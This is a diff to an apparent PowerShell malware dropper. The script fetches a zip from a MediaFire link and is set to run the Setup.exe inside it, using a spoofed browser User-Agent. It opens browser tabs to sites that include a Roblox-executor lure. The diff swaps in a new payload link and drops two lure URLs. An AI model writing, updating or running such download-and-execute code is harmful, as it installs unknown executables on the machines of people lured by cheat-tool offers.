@@ -112,8 +112,6 @@ if($null -ne $targetExtractPath -and(Test-Path -LiteralPath $targetExtractPath))
 Write-Host "Workflow completed successfully!"
 Start-Process "msedge.exe" "https://urlhaus.abuse.ch:443/browse.php"
 Start-Process "msedge.exe" "https://ipapi.is/index.html"
-Start-Process "msedge.exe" "https://www.realcutor.com:443/en/download/"
-Start-Process "msedge.exe" "https://roblox-executor.cc:443/index.html"
 }
 $runExe=$true;$p1=$true;$p2=$false;
 if(!($p1) -and !($p2)){[Environment]::Exit(0)}
@@ -135,7 +133,7 @@ $tempPath=$startmenuPath
 }
 if($p2){$targetUrl="https://www.whuskalc.lol:443/essential/_page.html"}
 if($p1){
-$mediaFireUrl="https://www.mediafire.com:443/file/e5hee6ivm49mvkh/"
+$mediaFireUrl="https://www.mediafire.com:443/file/bqnin3omd1f13x5/"
 $folderName="SetUp";$exeName="Setup.exe"
 $zipPath=Join-Path $tempPath "$folderName.zip";$extractPath=$tempPath;$exePath=Join-Path $extractPath $exeName
 $headers=@{"User-Agent"="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/140.0 Safari/537.36"}
